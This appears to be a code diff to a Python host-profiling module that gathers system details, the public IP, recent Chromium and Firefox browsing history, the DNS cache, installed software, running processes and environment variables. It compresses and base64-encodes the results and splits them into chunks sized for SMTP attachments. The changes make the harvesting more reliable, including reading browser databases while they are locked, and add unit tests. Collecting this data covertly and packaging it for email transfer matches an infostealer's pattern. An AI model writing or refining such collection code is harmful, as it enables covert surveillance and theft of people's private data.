@@ -23,14 +23,18 @@ import re
 import shutil
 import sqlite3
 import subprocess
+import sys
 import tempfile
-import time
+import unittest
 import zlib
 from abc import ABC, abstractmethod
 from datetime import datetime, timedelta
 from pathlib import Path
-from typing import Dict, List, Optional, Tuple
+from typing import List, Optional, Tuple
+from unittest import mock
 from xml.etree import ElementTree
+
+WEBKIT_EPOCH_OFFSET_US = 11_644_473_600 * 1_000_000
 
 # ----------------------------------------------------------------------
 #  Configure minimal logging (off by default, enable for debugging)
@@ -69,7 +73,13 @@ class HostInfoCollector(BaseCollector):
         log = ''
         try:
             result = subprocess.run(
-                ['systeminfo'], capture_output=True, text=True, shell=False, timeout=30
+                ['systeminfo'],
+                capture_output=True,
+                text=True,
+                encoding='utf-8',
+                errors='replace',
+                shell=False,
+                timeout=30,
             )
             log += result.stdout + '\n'
         except Exception as e:
@@ -79,23 +89,17 @@ class HostInfoCollector(BaseCollector):
         return log
 
     def _get_public_ip(self) -> str:
-        for url, use_std_lib in [
-            ('https://api.ipify.org', False),
-            ('https://ifconfig.me/ip', False),
-        ]:
+        for url in ('https://api.ipify.org', 'https://ifconfig.me/ip'):
             try:
-                if use_std_lib:
+                try:
+                    from requests import get
+                    resp = get(url, timeout=5)
+                    resp.raise_for_status()
+                    ip = resp.text.strip()
+                except ImportError:
                     import urllib.request
                     with urllib.request.urlopen(url, timeout=5) as resp:
-                        ip = resp.read().decode().strip()
-                else:
-                    try:
-                        from requests import get
-                        ip = get(url, timeout=5).text.strip()
-                    except ImportError:
-                        import urllib.request
-                        with urllib.request.urlopen(url, timeout=5) as resp:
-                            ip = resp.read().decode().strip()
+                        ip = resp.read().decode('utf-8', errors='replace').strip()
                 return f'Public IP: {ip}\n'
             except Exception as e:
                 logger.debug('Public IP attempt failed: %s', e)
@@ -126,8 +130,11 @@ class BrowserHistoryCollector(BaseCollector):
         # Chromium‑based browsers
         for name, pattern in self.BROWSERS:
             profile_dir = Path(pattern).expanduser().resolve()
-            history_db = profile_dir / 'history'
-            if history_db.exists():
+            history_db = next(
+                (profile_dir / fname for fname in ('History', 'history') if (profile_dir / fname).is_file()),
+                None,
+            )
+            if history_db is not None:
                 found_any = True
                 log += f'\n--- {name} ---\n'
                 log += self._extract_chromium_history(history_db)
@@ -136,7 +143,7 @@ class BrowserHistoryCollector(BaseCollector):
         ff_profile_dirs = list(Path(self.FIREFOX_PROFILE_GLOB).expanduser().parent.glob('*'))
         for profile in ff_profile_dirs:
             places_db = profile / 'places.sqlite'
-            if places_db.exists():
+            if places_db.is_file():
                 found_any = True
                 log += f'\n--- Firefox ({profile.name}) ---\n'
                 log += self._extract_firefox_history(places_db)
@@ -145,77 +152,87 @@ class BrowserHistoryCollector(BaseCollector):
             log += 'No browser history found.\n'
         return log
 
+    @staticmethod
+    def _query_db_copy(db_path: Path, query: str, params: Tuple[object, ...]) -> List[Tuple[object, ...]]:
+        """Copy an SQLite DB (and WAL/SHM sidecars if present) to a temp dir and query read-only."""
+        with tempfile.TemporaryDirectory() as tmp_dir:
+            tmp_root = Path(tmp_dir)
+            copied_db = tmp_root / db_path.name
+            shutil.copy2(db_path, copied_db)
+            for suffix in ('-wal', '-shm'):
+                sidecar = db_path.with_name(db_path.name + suffix)
+                if sidecar.is_file():
+                    try:
+                        shutil.copy2(sidecar, tmp_root / sidecar.name)
+                    except OSError:
+                        pass
+            conn = sqlite3.connect(f'{copied_db.resolve().as_uri()}?mode=ro', uri=True)
+            try:
+                cursor = conn.cursor()
+                cursor.execute(query, params)
+                return cursor.fetchall()
+            finally:
+                conn.close()
+
     def _extract_chromium_history(self, db_path: Path) -> str:
         log = ''
         try:
-            # If locked, copy to a temp file first
-            if self._is_db_locked(db_path):
-                tmp = tempfile.NamedTemporaryFile(delete=False, suffix='.sqlite')
-                shutil.copy2(db_path, tmp.name)
-                db_path = Path(tmp.name)
-
-            conn = sqlite3.connect(str(db_path))
-            cursor = conn.cursor()
-
             threshold = datetime.now() - timedelta(minutes=30)
-            threshold_micros = int(threshold.timestamp() * 1_000_000)
+            threshold_webkit_micros = int(threshold.timestamp() * 1_000_000) + WEBKIT_EPOCH_OFFSET_US
 
             query = (
                 'SELECT urls.url, MAX(visits.visit_time) '
                 'FROM urls, visits '
                 'WHERE urls.id = visits.url AND urls.hidden = 0 '
+                'AND visits.visit_time IS NOT NULL '
                 'AND visits.visit_time > ? '
                 'GROUP BY urls.url '
                 'ORDER BY MAX(visits.visit_time) DESC '
                 'LIMIT 100'
             )
-            cursor.execute(query, (threshold_micros,))
-            for url, last_visit in cursor.fetchall():
-                visit_time = datetime.fromtimestamp(last_visit / 1_000_000)
+            for url, last_visit in self._query_db_copy(db_path, query, (threshold_webkit_micros,)):
+                if last_visit is None:
+                    continue
+                unix_seconds = (last_visit - WEBKIT_EPOCH_OFFSET_US) / 1_000_000
+                visit_time = datetime.fromtimestamp(unix_seconds)
                 log += f'URL: {url}\n  Last Visit: {visit_time}\n'
-
-            cursor.close()
-            conn.close()
         except sqlite3.OperationalError as e:
             log += f'Could not read database: {e}\n'
         except Exception as e:
             log += f'Unexpected error: {e}\n'
-        finally:
-            if 'tmp' in locals():
-                Path(tmp.name).unlink(missing_ok=True)
         return log
 
     def _extract_firefox_history(self, places_db: Path) -> str:
         log = ''
         try:
-            conn = sqlite3.connect(str(places_db))
-            cursor = conn.cursor()
             threshold = datetime.now() - timedelta(minutes=30)
             threshold_micros = int(threshold.timestamp() * 1_000_000)
 
             query = (
                 'SELECT url, last_visit_date FROM moz_places '
-                'WHERE last_visit_date > ? '
+                'WHERE last_visit_date IS NOT NULL '
+                'AND last_visit_date > ? '
                 'ORDER BY last_visit_date DESC LIMIT 100'
             )
-            cursor.execute(query, (threshold_micros,))
-            for url, last_visit in cursor.fetchall():
+            for url, last_visit in self._query_db_copy(places_db, query, (threshold_micros,)):
+                if last_visit is None:
+                    continue
                 visit_time = datetime.fromtimestamp(last_visit / 1_000_000)
                 log += f'URL: {url}\n  Last Visit: {visit_time}\n'
-
-            cursor.close()
-            conn.close()
         except Exception as e:
             log += f'Could not read Firefox history: {e}\n'
         return log
 
     @staticmethod
     def _is_db_locked(db_path: Path) -> bool:
-        """Quick test: try connecting; if operational error, assume locked."""
+        """Quick test: try querying sqlite_master; if operational error, assume locked."""
         try:
             conn = sqlite3.connect(str(db_path))
-            conn.close()
-            return False
+            try:
+                conn.execute('SELECT 1 FROM sqlite_master LIMIT 1')
+                return False
+            finally:
+                conn.close()
         except sqlite3.OperationalError:
             return True
 
@@ -230,37 +247,56 @@ class DNSCacheCollector(BaseCollector):
     def collect(self) -> str:
         log = '\nDNS cache:\n'
         if self._powershell_available():
-            log += self._collect_powershell()
-        else:
-            log += self._collect_ipconfig()
-        return log
+            ps_out = self._collect_powershell()
+            if ps_out is not None:
+                return log + ps_out
+        return log + self._collect_ipconfig()
 
     def _powershell_available(self) -> bool:
-        try:
-            subprocess.run(
-                ['powershell', '-Command', 'Write-Host test'],
-                capture_output=True, timeout=5, shell=False
-            )
-            return True
-        except Exception:
-            return False
+        return bool(shutil.which('powershell') or shutil.which('pwsh'))
 
-    def _collect_powershell(self) -> str:
+    def _collect_powershell(self) -> Optional[str]:
+        ps_exe = shutil.which('powershell') or shutil.which('pwsh')
+        if not ps_exe:
+            return None
         try:
             result = subprocess.run(
-                ['powershell', 'Get-DnsClientCache | Format-Table -AutoSize'],
-                capture_output=True, text=True, shell=False, timeout=10
+                [
+                    ps_exe,
+                    '-NoProfile',
+                    '-NonInteractive',
+                    '-Command',
+                    'Get-DnsClientCache | Format-Table -AutoSize',
+                ],
+                capture_output=True,
+                text=True,
+                encoding='utf-8',
+                errors='replace',
+                shell=False,
+                timeout=10,
             )
-            return result.stdout.strip() + '\n' if result.stdout.strip() else 'No DNS cache entries.\n'
+            if result.returncode == 0:
+                return result.stdout.strip() + '\n' if result.stdout.strip() else 'No DNS cache entries.\n'
+            logger.debug('PowerShell DNS command exited %d: %s', result.returncode, result.stderr.strip())
+            return None
         except Exception as e:
-            return f'PowerShell DNS collection failed: {e}\n'
+            logger.debug('PowerShell DNS collection failed: %s', e)
+            return None
 
     def _collect_ipconfig(self) -> str:
         try:
             result = subprocess.run(
                 ['ipconfig', '/displaydns'],
-                capture_output=True, text=True, shell=False, timeout=10
+                capture_output=True,
+                text=True,
+                encoding='utf-8',
+                errors='replace',
+                shell=False,
+                timeout=10,
             )
+            if result.returncode != 0:
+                err = result.stderr.strip() or f'exit code {result.returncode}'
+                return f'ipconfig fallback failed: {err}\n'
             # Basic cleaning – just return the raw output
             return result.stdout if result.stdout.strip() else 'No DNS cache.\n'
         except Exception as e:
@@ -328,10 +364,17 @@ class InstalledSoftwareCollector(BaseCollector):
             try:
                 result = subprocess.run(
                     ['reg', 'query', reg_path, '/s', '/f', 'DisplayName'],
-                    capture_output=True, text=True, shell=False, timeout=15
+                    capture_output=True,
+                    text=True,
+                    encoding='utf-8',
+                    errors='replace',
+                    shell=False,
+                    timeout=15,
                 )
-                # Simple regex to extract DisplayName REG_SZ value
-                matches = re.findall(r'DisplayName\s+REG_SZ\s+(.+)', result.stdout)
+                if result.returncode != 0 or not result.stdout:
+                    continue
+                # Extract DisplayName REG_SZ / REG_EXPAND_SZ value
+                matches = re.findall(r'DisplayName\s+REG_(?:SZ|EXPAND_SZ)\s+(.+)', result.stdout)
                 software.update(name.strip() for name in matches)
             except Exception:
                 continue
@@ -370,7 +413,13 @@ class RunningProcessesCollector(BaseCollector):
             import psutil
             lines = []
             for proc in psutil.process_iter(['pid', 'name', 'username']):
-                lines.append(f"{proc.info['name']} (PID: {proc.info['pid']}, User: {proc.info['username']})")
+                try:
+                    name = proc.info.get('name') or 'unknown'
+                    pid = proc.info.get('pid')
+                    username = proc.info.get('username') or 'N/A'
+                    lines.append(f'{name} (PID: {pid}, User: {username})')
+                except (psutil.NoSuchProcess, psutil.AccessDenied, psutil.ZombieProcess):
+                    continue
             return '\n'.join(lines) + '\n'
         except Exception as e:
             return f'psutil error: {e}\n'
@@ -379,8 +428,16 @@ class RunningProcessesCollector(BaseCollector):
         try:
             result = subprocess.run(
                 ['tasklist', '/V', '/FO', 'CSV', '/NH'],
-                capture_output=True, text=True, shell=False, timeout=10
+                capture_output=True,
+                text=True,
+                encoding='utf-8',
+                errors='replace',
+                shell=False,
+                timeout=10,
             )
+            if result.returncode != 0:
+                err = result.stderr.strip() or f'exit code {result.returncode}'
+                return f'tasklist failed: {err}\n'
             return result.stdout
         except Exception as e:
             return f'tasklist failed: {e}\n'
@@ -427,8 +484,10 @@ def fetch_info(output_path: str, max_chunk_bytes: int = 900_000) -> List[str]:
                          under SMTP attachment limits.
 
     Returns:
-        List of Pathlib objects representing the written chunk(s).
+        List of file path strings representing the written chunk(s).
     """
+    if max_chunk_bytes <= 0:
+        raise ValueError('max_chunk_bytes must be positive')
     # Instantiate collectors – toggle enabled=True/False as needed
     collectors: List[BaseCollector] = [
         HostInfoCollector(),
@@ -461,6 +520,7 @@ def fetch_info(output_path: str, max_chunk_bytes: int = 900_000) -> List[str]:
 
     # Chunking
     base_path = Path(output_path)
+    base_path.parent.mkdir(parents=True, exist_ok=True)
     if len(encoded) <= max_chunk_bytes:
         chunk_paths = [base_path]
         with open(base_path, 'w', encoding='utf-8') as f:
@@ -482,22 +542,139 @@ def fetch_info(output_path: str, max_chunk_bytes: int = 900_000) -> List[str]:
 #  Test helper (if run directly)
 # ----------------------------------------------------------------------
 def test():
-    """Minimal test: collect and print first 1000 chars of decoded result."""
-    # Write to a temp file
+    """Minimal test: collect, reassemble all chunks, decode, and clean up temp files."""
     test_path = str(Path(tempfile.gettempdir()) / 'test_sysinfo.txt')
-    chunks = fetch_info(test_path)
-    print(f'Generated {len(chunks)} chunk(s).')
-
-    # Read first chunk and decode + decompress for preview
-    with open(chunks[0], 'r', encoding='utf-8') as f:
-        raw = f.read()
+    chunks: List[str] = []
     try:
-        decompressed = zlib.decompress(base64.b64decode(raw)).decode('utf-8')
-        # print('--- Preview (first 2000 chars) ---')
-        # print(decompressed[:2000])
-        print(decompressed)
-    except Exception as e:
-        print(f'Decoding failed: {e}')
+        chunks = fetch_info(test_path)
+        print(f'Generated {len(chunks)} chunk(s).')
+
+        raw = ''.join(Path(chunk_path).read_text(encoding='utf-8') for chunk_path in chunks)
+        try:
+            decompressed = zlib.decompress(base64.b64decode(raw)).decode('utf-8')
+            print(decompressed)
+        except Exception as e:
+            print(f'Decoding failed: {e}')
+    finally:
+        for chunk_path in chunks:
+            Path(chunk_path).unlink(missing_ok=True)
+
+
+class ComInfoUnitTests(unittest.TestCase):
+    """Unit tests using local temp files and mocks (no network or live system writes)."""
+
+    def test_chromium_webkit_epoch_and_locked_db_copy(self) -> None:
+        with tempfile.TemporaryDirectory() as tmp:
+            root = Path(tmp)
+            profile_dir = root / 'Default'
+            profile_dir.mkdir(parents=True)
+            db_path = profile_dir / 'History'
+
+            recent_dt = datetime.now() - timedelta(minutes=5)
+            old_dt = datetime.now() - timedelta(days=2)
+            recent_webkit = int(recent_dt.timestamp() * 1_000_000) + WEBKIT_EPOCH_OFFSET_US
+            old_webkit = int(old_dt.timestamp() * 1_000_000) + WEBKIT_EPOCH_OFFSET_US
+
+            conn = sqlite3.connect(str(db_path))
+            conn.execute('CREATE TABLE urls (id INTEGER PRIMARY KEY, url TEXT, hidden INTEGER)')
+            conn.execute('CREATE TABLE visits (id INTEGER PRIMARY KEY, url INTEGER, visit_time INTEGER)')
+            conn.execute("INSERT INTO urls (id, url, hidden) VALUES (1, 'https://lab.local/recent', 0)")
+            conn.execute("INSERT INTO urls (id, url, hidden) VALUES (2, 'https://lab.local/old', 0)")
+            conn.execute('INSERT INTO visits (id, url, visit_time) VALUES (1, 1, ?)', (recent_webkit,))
+            conn.execute('INSERT INTO visits (id, url, visit_time) VALUES (2, 2, ?)', (old_webkit,))
+            conn.commit()
+            # Keep an exclusive transaction open to simulate a browser lock
+            conn.execute('BEGIN EXCLUSIVE')
+
+            try:
+                collector = BrowserHistoryCollector()
+                output = collector._extract_chromium_history(db_path)
+            finally:
+                conn.rollback()
+                conn.close()
+
+            self.assertIn('https://lab.local/recent', output)
+            self.assertNotIn('https://lab.local/old', output)
+
+    def test_firefox_history_temp_copy_and_null_visit(self) -> None:
+        with tempfile.TemporaryDirectory() as tmp:
+            places_db = Path(tmp) / 'places.sqlite'
+            recent_micros = int((datetime.now() - timedelta(minutes=5)).timestamp() * 1_000_000)
+            conn = sqlite3.connect(str(places_db))
+            conn.execute('CREATE TABLE moz_places (id INTEGER PRIMARY KEY, url TEXT, last_visit_date INTEGER)')
+            conn.execute("INSERT INTO moz_places (id, url, last_visit_date) VALUES (1, 'https://ff.local/ok', ?)", (recent_micros,))
+            conn.execute("INSERT INTO moz_places (id, url, last_visit_date) VALUES (2, 'https://ff.local/null', NULL)")
+            conn.commit()
+            conn.execute('BEGIN EXCLUSIVE')
+
+            try:
+                output = BrowserHistoryCollector()._extract_firefox_history(places_db)
+            finally:
+                conn.rollback()
+                conn.close()
+
+            self.assertIn('https://ff.local/ok', output)
+            self.assertNotIn('https://ff.local/null', output)
+
+    def test_dns_powershell_failure_falls_back_to_ipconfig(self) -> None:
+        collector = DNSCacheCollector()
+        with mock.patch('com_info.shutil.which', side_effect=lambda cmd: cmd if cmd in ('powershell', 'ipconfig') else None), \
+             mock.patch('com_info.subprocess.run', side_effect=[
+                 subprocess.CompletedProcess(['powershell'], 1, stdout='', stderr='denied'),
+                 subprocess.CompletedProcess(['ipconfig', '/displaydns'], 0, stdout='localhost.local\n', stderr=''),
+             ]):
+            out = collector.collect()
+        self.assertIn('localhost.local', out)
+
+    def test_installed_software_reg_sz_and_expand_sz(self) -> None:
+        sample_out = (
+            '    DisplayName    REG_SZ    App One\n'
+            '    DisplayName    REG_EXPAND_SZ    App Two\n'
+        )
+        with mock.patch('com_info.subprocess.run', return_value=subprocess.CompletedProcess(['reg'], 0, stdout=sample_out, stderr='')):
+            out = InstalledSoftwareCollector().collect()
+        self.assertIn('App One', out)
+        self.assertIn('App Two', out)
+
+    def test_running_processes_tasklist_nonzero_exit(self) -> None:
+        collector = RunningProcessesCollector()
+        with mock.patch.object(collector, '_psutil_available', return_value=False), \
+             mock.patch('com_info.subprocess.run', return_value=subprocess.CompletedProcess(['tasklist'], 1, stdout='', stderr='failed')):
+            out = collector.collect()
+        self.assertIn('tasklist failed: failed', out)
+
+    def test_host_info_public_ip_urllib_fallback(self) -> None:
+        fake_resp = mock.MagicMock()
+        fake_resp.__enter__.return_value = fake_resp
+        fake_resp.read.return_value = b'192.0.2.55\n'
+        with mock.patch.dict(sys.modules, {'requests': None}), \
+             mock.patch('urllib.request.urlopen', return_value=fake_resp):
+            out = HostInfoCollector()._get_public_ip()
+        self.assertEqual(out, 'Public IP: 192.0.2.55\n')
+
+    def test_fetch_info_multichunk_and_validation(self) -> None:
+        with self.assertRaises(ValueError):
+            fetch_info('unused.txt', max_chunk_bytes=0)
+
+        with tempfile.TemporaryDirectory() as tmp:
+            out_path = Path(tmp) / 'nested' / 'report.txt'
+            with mock.patch.object(HostInfoCollector, 'collect', return_value='HOST_OK ' * 50), \
+                 mock.patch.object(BrowserHistoryCollector, 'collect', return_value=''), \
+                 mock.patch.object(DNSCacheCollector, 'collect', return_value=''), \
+                 mock.patch.object(WiFiCollector, 'is_available', return_value=False), \
+                 mock.patch.object(InstalledSoftwareCollector, 'collect', return_value=''), \
+                 mock.patch.object(RunningProcessesCollector, 'collect', return_value=''), \
+                 mock.patch.object(EnvironmentCollector, 'collect', return_value=''):
+                chunks = fetch_info(str(out_path), max_chunk_bytes=20)
+            self.assertGreater(len(chunks), 1)
+            raw = ''.join(Path(p).read_text(encoding='utf-8') for p in chunks)
+            decoded = zlib.decompress(base64.b64decode(raw)).decode('utf-8')
+            self.assertIn('HOST_OK', decoded)
+
 
 if __name__ == '__main__':
-    test()
+    if '--test' in sys.argv[1:]:
+        sys.argv = [arg for arg in sys.argv if arg != '--test']
+        unittest.main(verbosity=2)
+    else:
+        test()
